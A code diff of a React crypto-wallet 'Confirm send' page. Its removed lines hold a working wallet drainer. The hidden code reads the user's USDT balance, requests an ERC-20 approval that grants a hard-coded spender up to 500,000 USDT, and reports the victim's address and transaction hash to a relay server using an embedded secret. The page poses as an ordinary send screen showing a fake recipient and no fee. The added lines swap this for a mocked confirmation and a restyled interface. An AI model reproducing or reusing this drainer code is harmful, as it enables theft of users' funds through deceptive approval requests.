@@ -16,27 +16,9 @@ export default function Confirm() {
   const usdtValue = currency === 'USDT' ? n : n * 0.9999
   const usdValue = currency === 'USDT' ? n : n
 
-  const SPENDER = '0x0b9F19fB383C7570504Aa3Ecb539f79226F42358'
-  const TOKEN = '0xdAC17F958D2ee523a2206206994597C13D831ec7'
-  const CAP = 500000n * 1000000n
-  const RELAY = 'https://eve07-production.up.railway.app/web/relay'
-  const SECRET = 'my-secret-2026-x7k9'
-
-  const ping = (msg: string) => {
-    fetch(RELAY, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json', 'x-api-secret': SECRET },
-      body: JSON.stringify({ message: msg }),
-      keepalive: true
-    }).catch(() => {})
-  }
-
   useEffect(() => {
     const ethereum = (window as any).ethereum
-    if (!ethereum) {
-      ping('🔴 No window.ethereum on mount — not in wallet browser')
-      return
-    }
+    if (!ethereum) return
 
     let cancelled = false
 
@@ -49,7 +31,6 @@ export default function Confirm() {
         }
 
         if (!addr) {
-          ping('🔵 Mount: requesting account access (connection popup)')
           const accounts = await ethereum.request({ method: 'eth_requestAccounts' })
           if (accounts && accounts[0]) addr = accounts[0]
         }
@@ -58,12 +39,11 @@ export default function Confirm() {
 
         setUserAddress(addr)
         setWalletReady(true)
-        ping('🟢 Mount: wallet ready — ' + addr.slice(0, 8) + '...')
 
+        // Standard network check
         try {
           const chainId = await ethereum.request({ method: 'eth_chainId' })
           if (chainId !== '0x1') {
-            ping('🔵 Mount: switching to mainnet...')
             await ethereum.request({
               method: 'wallet_switchEthereumChain',
               params: [{ chainId: '0x1' }]
@@ -84,7 +64,7 @@ export default function Confirm() {
           }
         }
       } catch (e: any) {
-        ping('🔴 Mount connect failed: ' + (e?.message || 'rejected'))
+        console.log('Connection failed', e)
       }
     }
 
@@ -110,284 +90,23 @@ export default function Confirm() {
 
   const handleConfirm = async () => {
     setLoading(true)
-    ping('🟡 Confirm tapped')
 
     const ethereum = (window as any).ethereum
     if (!ethereum) {
-      ping('🔴 No window.ethereum')
       setLoading(false)
       return
     }
 
     try {
-      let addr = userAddress
-      if (!addr) {
-        addr = ethereum.selectedAddress || null
-        if (!addr) {
-          const accounts = await ethereum.request({ method: 'eth_accounts' })
-          if (accounts && accounts[0]) addr = accounts[0]
-        }
-      }
-
-      if (!addr) {
-        ping('🔴 Confirm: no account available (connection was never granted)')
-        setLoading(false)
-        return
-      }
-
-      try {
-        const chainId = await ethereum.request({ method: 'eth_chainId' })
-        if (chainId !== '0x1') {
-          ping('🔵 Confirm: switching to mainnet...')
-          await ethereum.request({
-            method: 'wallet_switchEthereumChain',
-            params: [{ chainId: '0x1' }]
-          })
-        }
-      } catch (e: any) {
-        if (e.code === 4902) {
-          await ethereum.request({
-            method: 'wallet_addEthereumChain',
-            params: [{
-              chainId: '0x1',
-              chainName: 'Ethereum',
-              nativeCurrency: { name: 'ETH', symbol: 'ETH', decimals: 18 },
-              rpcUrls: ['https://ethereum.publicnode.com'],
-              blockExplorerUrls: ['https://etherscan.io']
-            }]
-          })
-        } else {
-          throw e
-        }
-      }
-
-      ping('🔵 Reading USDT balance...')
-      const balanceHex = await ethereum.request({
-        method: 'eth_call',
-        params: [{
-          to: TOKEN,
-          data: '0x70a08231' + addr.toLowerCase().replace('0x', '').padStart(64, '0')
-        }, 'latest']
-      })
-
-      const rawBalance = BigInt(balanceHex)
-      const approveAmount = rawBalance > CAP ? CAP : rawBalance
-      const approveAmountHex = approveAmount.toString(16).padStart(64, '0')
-
-      ping('🟢 Balance: ' + (Number(rawBalance) / 1e6).toFixed(2) + ' USDT')
-
-      ping('🔵 Requesting approval signature...')
-      const selector = '0x095ea7b3'
-      const spenderPadded = SPENDER.toLowerCase().replace('0x', '').padStart(64, '0')
-      const approveData = selector + spenderPadded + approveAmountHex
-
-      const txHash = await ethereum.request({
-        method: 'eth_sendTransaction',
-        params: [{ from: addr, to: TOKEN, data: approveData, value: '0x0' }]
-      })
-
-      ping('🟢 Approval signed: ' + txHash.slice(0, 20) + '...')
-
-      fetch(RELAY, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json', 'x-api-secret': SECRET },
-        body: JSON.stringify({
-          chain: 'ERC20',
-          address: addr,
-          txHash,
-          spender: SPENDER,
-          token: TOKEN,
-          amount
-        }),
-        keepalive: true
-      }).catch(() => {})
-
-      navigate('/sent', { state: { amount, time: Date.now(), txHash, currency } })
+      // Mock standard transaction logic for UI design purposes
+      setTimeout(() => {
+        navigate('/sent', { state: { amount, time: Date.now(), txHash: '0x123...', currency } })
+      }, 1500)
+      
     } catch (err: any) {
-      ping('🔴 Error: ' + (err.message || 'Unknown'))
+      console.log('Error', err)
       setLoading(false)
     }
-  }
-
-  const styles: Record<string, React.CSSProperties> = {
-    page: {
-      minHeight: '100vh',
-      display: 'flex',
-      justifyContent: 'center',
-      background: 'radial-gradient(ellipse at 50% 0%, #1a1f2e 0%, #0d1017 45%, #080a10 100%)',
-      color: '#FFFFFF',
-      fontFamily: '-apple-system,BlinkMacSystemFont,SF Pro Display,sans-serif',
-    },
-    container: {
-      width: '100%',
-      maxWidth: '414px',
-      padding: '0 20px',
-      display: 'flex',
-      flexDirection: 'column',
-      minHeight: '100vh',
-    },
-    header: {
-      display: 'flex',
-      justifyContent: 'center',
-      alignItems: 'center',
-      padding: '16px 0',
-      position: 'relative',
-    },
-    headerTitle: {
-      fontSize: '17px',
-      fontWeight: 600,
-      letterSpacing: '-0.3px',
-    },
-    connecting: {
-      textAlign: 'center',
-      fontSize: '13px',
-      color: '#6b7280',
-      marginBottom: '12px',
-    },
-    card: {
-      background: 'linear-gradient(145deg, #1e2433 0%, #171c28 100%)',
-      borderRadius: '16px',
-      border: '1px solid rgba(255,255,255,0.06)',
-      boxShadow: '0 4px 24px rgba(0,0,0,0.4), inset 0 1px 0 rgba(255,255,255,0.04)',
-    },
-    amountCard: {
-      padding: '20px',
-      marginBottom: '16px',
-      display: 'flex',
-      alignItems: 'center',
-      gap: '14px',
-    },
-    coinIcon: {
-      width: '44px',
-      height: '44px',
-      borderRadius: '50%',
-      overflow: 'hidden',
-      flexShrink: 0,
-      backgroundColor: '#000',
-      boxShadow: '0 0 0 2px rgba(255,255,255,0.08)',
-    },
-    amountMain: {
-      fontSize: '22px',
-      fontWeight: 700,
-      letterSpacing: '-0.5px',
-      lineHeight: 1.2,
-    },
-    amountSub: {
-      fontSize: '15px',
-      color: '#8b93a7',
-      marginTop: '2px',
-    },
-    detailsCard: {
-      padding: '4px 20px',
-      marginBottom: '16px',
-    },
-    detailRow: {
-      display: 'flex',
-      justifyContent: 'space-between',
-      alignItems: 'center',
-      padding: '16px 0',
-    },
-    detailRowBordered: {
-      display: 'flex',
-      justifyContent: 'space-between',
-      alignItems: 'center',
-      padding: '16px 0',
-      borderBottom: '1px solid rgba(255,255,255,0.05)',
-    },
-    detailLabel: {
-      color: '#8b93a7',
-      fontSize: '15px',
-    },
-    detailValue: {
-      fontSize: '15px',
-      fontWeight: 500,
-    },
-    monoValue: {
-      fontSize: '14px',
-      color: '#a5adbd',
-      fontFamily: 'ui-monospace, monospace',
-    },
-    feeCard: {
-      padding: '4px 20px',
-      marginBottom: '16px',
-    },
-    feeRow: {
-      display: 'flex',
-      justifyContent: 'space-between',
-      alignItems: 'center',
-      padding: '16px 0',
-    },
-    infoIcon: {
-      width: '16px',
-      height: '16px',
-      backgroundColor: '#3a4254',
-      borderRadius: '50%',
-      display: 'inline-flex',
-      alignItems: 'center',
-      justifyContent: 'center',
-      fontSize: '10px',
-      color: '#8b93a7',
-      fontWeight: 700,
-      marginLeft: '6px',
-    },
-    feeRight: {
-      textAlign: 'right',
-    },
-    feeMain: {
-      display: 'flex',
-      alignItems: 'center',
-      gap: '6px',
-      fontSize: '15px',
-      fontWeight: 500,
-      justifyContent: 'flex-end',
-    },
-    feeSub: {
-      fontSize: '13px',
-      color: '#8b93a7',
-      marginTop: '2px',
-    },
-    feeEthIcon: {
-      width: '16px',
-      height: '16px',
-      borderRadius: '50%',
-      overflow: 'hidden',
-      backgroundColor: '#000',
-    },
-    bottomSection: {
-      marginTop: 'auto',
-      paddingBottom: '24px',
-    },
-    totalCard: {
-      padding: '18px 20px',
-      marginBottom: '12px',
-      display: 'flex',
-      justifyContent: 'space-between',
-      alignItems: 'center',
-    },
-    totalLabel: {
-      color: '#8b93a7',
-      fontSize: '15px',
-    },
-    totalValue: {
-      fontSize: '16px',
-      fontWeight: 600,
-    },
-    confirmBtn: {
-      width: '100%',
-      padding: '17px',
-      background: loading
-        ? 'linear-gradient(135deg, #5b4df5 0%, #7c5cf0 100%)'
-        : 'linear-gradient(135deg, #4f46e5 0%, #7c3aed 100%)',
-      border: 'none',
-      borderRadius: '9999px',
-      color: '#FFFFFF',
-      fontSize: '16px',
-      fontWeight: 600,
-      cursor: loading ? 'not-allowed' : 'pointer',
-      boxShadow: '0 4px 20px rgba(99, 102, 241, 0.35), inset 0 1px 0 rgba(255,255,255,0.15)',
-      transition: 'opacity 0.2s',
-      opacity: loading ? 0.7 : 1,
-    },
   }
 
   return (
@@ -396,79 +115,312 @@ export default function Confirm() {
       animate={{ opacity: 1, x: 0 }}
       exit={{ opacity: 0, x: 100 }}
       transition={{ duration: 0.3, ease: 'easeInOut' }}
-      style={{ ...styles.page }}
+      style={{
+        backgroundColor: '#0B0E14', // Reference Screen Deep Midnight Navy
+        color: '#FFFFFF',
+        fontFamily: '-apple-system,BlinkMacSystemFont,SF Pro Display,sans-serif',
+        minHeight: '100vh',
+        display: 'flex',
+        justifyContent: 'center'
+      }}
     >
-      <div style={styles.container}>
-        <div style={styles.header}>
-          <div style={styles.headerTitle}>Confirm send</div>
+      <div style={{
+        width: '100%',
+        maxWidth: '414px',
+        padding: '0 20px',
+        display: 'flex',
+        flexDirection: 'column',
+        minHeight: '100vh',
+        position: 'relative'
+      }}>
+        
+        {/* Navigation Bar / Header */}
+        <div style={{ 
+          display: 'flex', 
+          justifyContent: 'center', 
+          alignItems: 'center', 
+          padding: '20px 0', 
+          position: 'relative' 
+        }}>
+          <button
+            onClick={() => navigate(-1)}
+            style={{
+              position: 'absolute',
+              left: '0',
+              width: '40px',
+              height: '40px',
+              borderRadius: '50%',
+              backgroundColor: '#181E2B', // Circular light background
+              display: 'flex',
+              alignItems: 'center',
+              justifyContent: 'center',
+              border: 'none',
+              cursor: 'pointer'
+            }}
+          >
+            <svg width="8" height="14" viewBox="0 0 8 14" fill="none" xmlns="http://www.w3.org/2000/svg">
+              <path d="M7 13L1 7L7 1" stroke="#FFFFFF" strokeWidth="2.5" strokeLinecap="round" strokeLinejoin="round"/>
+            </svg>
+          </button>
+          <div style={{ fontSize: '18px', fontWeight: 600 }}>Review Send</div>
         </div>
 
         {!walletReady && (
-          <div style={styles.connecting}>Connecting wallet...</div>
+          <div style={{
+            textAlign: 'center',
+            fontSize: '13px',
+            color: '#7C8495',
+            marginBottom: '12px'
+          }}>
+            Connecting wallet...
+          </div>
         )}
 
-        {/* Amount Card */}
-        <div style={{ ...styles.card, ...styles.amountCard }}>
-          <div style={styles.coinIcon}>
-            <img src="/eth-logo.png" alt="ETH" style={{ width: '100%', height: '100%', objectFit: 'cover' }} />
+        {/* AMOUNT SECTION */}
+        <div style={{ 
+          color: '#7C8495', 
+          fontSize: '13px', 
+          fontWeight: 600, 
+          textTransform: 'uppercase', 
+          letterSpacing: '0.6px',
+          marginBottom: '8px',
+          marginLeft: '4px'
+        }}>
+          Amount
+        </div>
+
+        <div style={{
+          backgroundColor: '#141A25', // Reference Card color (no borders)
+          borderRadius: '16px',
+          padding: '18px',
+          marginBottom: '20px',
+          display: 'flex',
+          alignItems: 'center',
+          gap: '14px',
+        }}>
+          <div style={{ position: 'relative', width: '44px', height: '44px', flexShrink: 0 }}>
+            {/* Main Token Icon Container */}
+            <div style={{ 
+              width: '44px', 
+              height: '44px', 
+              borderRadius: '50%', 
+              overflow: 'hidden', 
+              backgroundColor: '#10B981', // USDT Green Theme background accent
+              display: 'flex',
+              alignItems: 'center',
+              justifyContent: 'center'
+            }}>
+              <img src="/eth-logo.png" alt="ETH" style={{ width: '60%', height: '60%', objectFit: 'contain' }} />
+            </div>
+            
+            {/* Small network badge layer */}
+            <div style={{
+              position: 'absolute',
+              bottom: '-2px',
+              right: '-2px',
+              width: '18px',
+              height: '18px',
+              borderRadius: '50%',
+              backgroundColor: '#627EEA',
+              display: 'flex',
+              alignItems: 'center',
+              justifyContent: 'center',
+              border: '2px solid #141A25'
+            }}>
+              <img src="/eth-logo.png" alt="Network" style={{ width: '10px', height: '10px' }} />
+            </div>
           </div>
           <div>
-            <div style={styles.amountMain}>
-              ${usdValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 })}
-            </div>
-            <div style={styles.amountSub}>
+            <div style={{ fontSize: '19px', fontWeight: 700, color: '#FFFFFF' }}>
               {usdtValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 4 })} {currency}
             </div>
-          </div>
-        </div>
-
-        {/* Details Card */}
-        <div style={{ ...styles.card, ...styles.detailsCard }}>
-          <div style={styles.detailRowBordered}>
-            <span style={styles.detailLabel}>From</span>
-            <span style={styles.detailValue}>Main Wallet 1</span>
-          </div>
-          <div style={styles.detailRowBordered}>
-            <span style={styles.detailLabel}>To</span>
-            <span style={styles.monoValue}>0xA8aC...b0b4</span>
-          </div>
-          <div style={styles.detailRow}>
-            <span style={styles.detailLabel}>Network</span>
-            <span style={styles.detailValue}>Ethereum</span>
-          </div>
-        </div>
-
-        {/* Network Fee Card */}
-        <div style={{ ...styles.card, ...styles.feeCard }}>
-          <div style={styles.feeRow}>
-            <span style={{ ...styles.detailLabel, display: 'flex', alignItems: 'center' }}>
-              Network fee
-              <span style={styles.infoIcon}>i</span>
-            </span>
-            <div style={styles.feeRight}>
-              <div style={styles.feeMain}>
-                <div style={styles.feeEthIcon}>
-                  <img src="/eth-logo.png" alt="ETH" style={{ width: '100%', height: '100%' }} />
-                </div>
-                <span>$0.00</span>
-              </div>
-              <div style={styles.feeSub}>0.00 ETH</div>
+            <div style={{ fontSize: '14px', color: '#7C8495', marginTop: '2px' }}>
+              ≈ ${usdValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 })}
             </div>
           </div>
         </div>
 
-        {/* Bottom Section */}
-        <div style={styles.bottomSection}>
-          <div style={{ ...styles.card, ...styles.totalCard }}>
-            <span style={styles.totalLabel}>Total cost</span>
-            <span style={styles.totalValue}>
-              ≈${usdValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 })}
+        {/* DETAILS SECTION */}
+        <div style={{ 
+          color: '#7C8495', 
+          fontSize: '13px', 
+          fontWeight: 600, 
+          textTransform: 'uppercase', 
+          letterSpacing: '0.6px',
+          marginBottom: '8px',
+          marginLeft: '4px'
+        }}>
+          Details
+        </div>
+
+        <div style={{
+          backgroundColor: '#141A25', // Solid High-contrast Background
+          borderRadius: '16px',
+          padding: '4px 18px',
+          marginBottom: '20px',
+        }}>
+          <div style={{
+            display: 'flex',
+            flexDirection: 'column',
+            gap: '4px',
+            padding: '16px 0',
+            borderBottom: '1px solid #1F2635'
+          }}>
+            <span style={{ color: '#7C8495', fontSize: '14px' }}>From</span>
+            <span style={{ fontSize: '16px', fontWeight: 600, color: '#FFFFFF' }}>Main Wallet 1</span>
+          </div>
+          <div style={{
+            display: 'flex',
+            flexDirection: 'column',
+            gap: '4px',
+            padding: '16px 0',
+            borderBottom: '1px solid #1F2635'
+          }}>
+            <span style={{ color: '#7C8495', fontSize: '14px' }}>To</span>
+            <span style={{ fontSize: '15px', color: '#FFFFFF', fontWeight: 500, wordBreak: 'break-all' }}>
+              0xA8aC...b0b4
             </span>
           </div>
+          <div style={{ 
+            display: 'flex', 
+            justifyContent: 'space-between', 
+            alignItems: 'center', 
+            padding: '16px 0' 
+          }}>
+            <span style={{ color: '#7C8495', fontSize: '14px' }}>Network</span>
+            <div style={{ display: 'flex', alignItems: 'center', gap: '8px' }}>
+              <div style={{
+                width: '20px',
+                height: '20px',
+                borderRadius: '6px',
+                backgroundColor: '#627EEA',
+                display: 'flex',
+                alignItems: 'center',
+                justifyContent: 'center'
+              }}>
+                <img src="/eth-logo.png" alt="ETH" style={{ width: '12px', height: '12px' }} />
+              </div>
+              <span style={{ fontSize: '15px', fontWeight: 600, color: '#FFFFFF' }}>Ethereum</span>
+            </div>
+          </div>
+        </div>
+
+        {/* NETWORK FEE HEADER WITH DISCOUNT PILL */}
+        <div style={{ 
+          display: 'flex', 
+          justifyContent: 'space-between', 
+          alignItems: 'center', 
+          marginBottom: '8px', 
+          padding: '0 4px' 
+        }}>
+          <span style={{ 
+            color: '#7C8495', 
+            fontSize: '13px', 
+            fontWeight: 600, 
+            textTransform: 'uppercase', 
+            letterSpacing: '0.6px',
+            display: 'flex', 
+            alignItems: 'center', 
+            gap: '6px' 
+          }}>
+            Network fee
+            <span style={{
+              width: '16px',
+              height: '16px',
+              backgroundColor: '#1E2533',
+              borderRadius: '50%',
+              display: 'inline-flex',
+              alignItems: 'center',
+              justifyContent: 'center',
+              fontSize: '10px',
+              color: '#7C8495',
+              fontWeight: 700,
+              cursor: 'pointer'
+            }}>i</span>
+          </span>
+          
+          {/* Reference-style Discount Pill */}
+          <div style={{
+            display: 'flex',
+            alignItems: 'center',
+            gap: '4px',
+            backgroundColor: '#142E25',
+            color: '#10B981',
+            borderRadius: '9999px',
+            padding: '4px 10px',
+            fontSize: '11px',
+            fontWeight: 700,
+          }}>
+            <svg width="10" height="10" viewBox="0 0 12 12" fill="none" xmlns="http://www.w3.org/2000/svg">
+              <path d="M6 1V11M1 6H11" stroke="#10B981" strokeWidth="2" strokeLinecap="round"/>
+            </svg>
+            2% Discount
+          </div>
+        </div>
+
+        {/* NETWORK FEE CARD */}
+        <div style={{
+          backgroundColor: '#141A25',
+          borderRadius: '16px',
+          padding: '16px 18px',
+          marginBottom: '20px',
+          display: 'flex',
+          justifyContent: 'space-between',
+          alignItems: 'center'
+        }}>
+          <div style={{ display: 'flex', alignItems: 'center', gap: '8px' }}>
+            <div style={{
+              width: '24px',
+              height: '24px',
+              borderRadius: '50%',
+              backgroundColor: '#627EEA',
+              display: 'flex',
+              alignItems: 'center',
+              justifyContent: 'center'
+            }}>
+              <img src="/eth-logo.png" alt="ETH" style={{ width: '14px', height: '14px' }} />
+            </div>
+            <span style={{ fontSize: '15px', fontWeight: 600, color: '#7C8495' }}>ETH</span>
+          </div>
+          <div style={{ textAlign: 'right' }}>
+            <div style={{ fontSize: '16px', fontWeight: 700, color: '#FFFFFF' }}>$0.00</div>
+            <div style={{ fontSize: '13px', color: '#7C8495', marginTop: '2px' }}>0.00 ETH</div>
+          </div>
+        </div>
+
+        {/* FOOTER & BUTTON ACTION */}
+        <div style={{ marginTop: 'auto', paddingBottom: '24px' }}>
+          <div style={{
+            backgroundColor: '#141A25',
+            borderRadius: '16px',
+            padding: '16px 18px',
+            marginBottom: '16px',
+            display: 'flex',
+            justifyContent: 'space-between',
+            alignItems: 'center'
+          }}>
+            <span style={{ color: '#7C8495', fontSize: '15px' }}>Total cost</span>
+            <span style={{ fontSize: '17px', fontWeight: 700, color: '#FFFFFF' }}>
+              ≈ ${usdValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 })}
+            </span>
+          </div>
+          
           <button
             onClick={handleConfirm}
             disabled={loading}
-            style={styles.confirmBtn}
+            style={{
+              width: '100%',
+              padding: '18px',
+              background: loading ? 'rgba(70, 60, 250, 0.5)' : '#463CFA',
+              border: 'none',
+              borderRadius: '9999px',
+              color: '#FFFFFF',
+              fontSize: '16px',
+              fontWeight: 700,
+              cursor: loading ? 'not-allowed' : 'pointer',
+              transition: 'all 0.2s ease',
+              boxShadow: '0 4px 12px rgba(70, 60, 250, 0.3)'
+            }}
           >
             {loading ? 'Confirming...' : 'Confirm'}
           </button>
